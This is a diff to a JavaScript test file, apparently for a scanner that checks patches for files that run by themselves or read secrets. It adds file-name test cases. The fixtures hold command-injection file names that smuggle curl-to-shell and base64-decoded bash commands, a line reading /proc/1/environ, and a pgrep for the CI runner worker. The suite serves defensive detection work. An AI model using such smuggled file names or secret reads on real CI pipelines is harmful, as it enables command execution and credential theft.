@@ -642,7 +642,9 @@ test('files that run by themselves are read for what they do', () => {
     ['scripts/capture.sh', un('+cat /proc/1/envir¦on > out'), 'secret-reader'],
     ['src/$(echo${IFS}aWQ=|base64${IFS}-d|bash).txt', '+x', 'workflow-code'],
     ['src/`id`.txt', '+x', 'workflow-code'],
-    ['src/a`1.b`c`.cs', '+x', 'workflow-code'],
+    ['src/a`1.b`curl a.invalid`.cs', '+x', 'workflow-code'],
+    ['src/`env`.snap', '+x', 'workflow-code'],
+    ['src/`build` or `curl a.invalid`.snap', '+x', 'workflow-code'],
     ['src/a;curl a.invalid|sh`.cs', '+x', 'workflow-code'],
     ['src/`Type` `curl a.invalid`.txt', '+x', 'workflow-code'],
     ['tools/a.py', '+pid = os.popen("pgrep -f Runner.Worker").read()', 'secret-reader'],
@@ -663,6 +665,7 @@ test('files that run by themselves are read for what they do', () => {
     ['routes/$id.tsx', '+x'], ['src/routes/[slug]/+page.ts', '+x'], ['docs/Children & Folk; notes.md', '+x'],
     ['snapshots/typed_dict.md_-_`TypedDict`_-_Class.snap', '+x'],
     ['src/Models/Repository`1.cs', '+x'], ['src/Models/Repository`.cs', '+x'], ['src/Models/Repository``````.cs', '+x'],
+    ['snapshots/cli__get_info_for_package_`my-app`_(npm@10.5.0).snap', '+x'], ['snapshots/cli__trace_`button.tsx`_or_`dev`.snap', '+x'],
     ['dist/pnpm.cjs', '+env = env || process.env; print(os.environ)', ...Array(20).fill('+const nothing = "to see here";'), '+return buf.toString("base64", i);'],
     ['dist/index.js', '+ * See: https://github.com/actions/runner/blob/main/src/Runner.Worker/ActionCommandManager.cs#L646'],
   ]) assert.deepEqual([ids(patch(name, ...lines)), verdict(patch(name, ...lines))], [[], 'clean'], name);
